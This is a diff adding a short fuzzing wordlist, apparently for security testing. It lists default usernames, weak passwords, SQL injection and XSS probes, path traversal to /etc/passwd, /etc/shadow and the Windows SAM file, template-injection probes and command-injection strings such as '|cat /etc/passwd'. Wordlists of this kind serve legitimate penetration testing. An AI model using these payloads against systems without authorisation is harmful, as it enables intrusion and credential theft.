@@ -1,0 +1,62 @@
+admin
+administrator
+root
+test
+guest
+info
+adm
+mysql
+user
+password
+pass
+123456
+12345678
+abc123
+qwerty
+monkey
+master
+dragon
+login
+princess
+football
+shadow
+sunshine
+trustno1
+iloveyou
+batman
+access
+hello
+charlie
+donald
+' OR '1'='1
+' OR '1'='1'--
+" OR "1"="1
+' OR 1=1--
+admin'--
+1' OR '1'='1
+' UNION SELECT NULL--
+' UNION SELECT 1,2,3--
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+"><script>alert(document.cookie)</script>
+javascript:alert(1)
+../
+../../
+../../../etc/passwd
+../../../etc/shadow
+..\\..\\..\\windows\\system32\\config\\sam
+/etc/passwd
+/etc/shadow
+%00
+%0a
+%0d%0a
+${7*7}
+{{7*7}}
+#{7*7}
+$(whoami)
+;ls -la
+|cat /etc/passwd
+&& whoami
+; whoami
+`whoami`
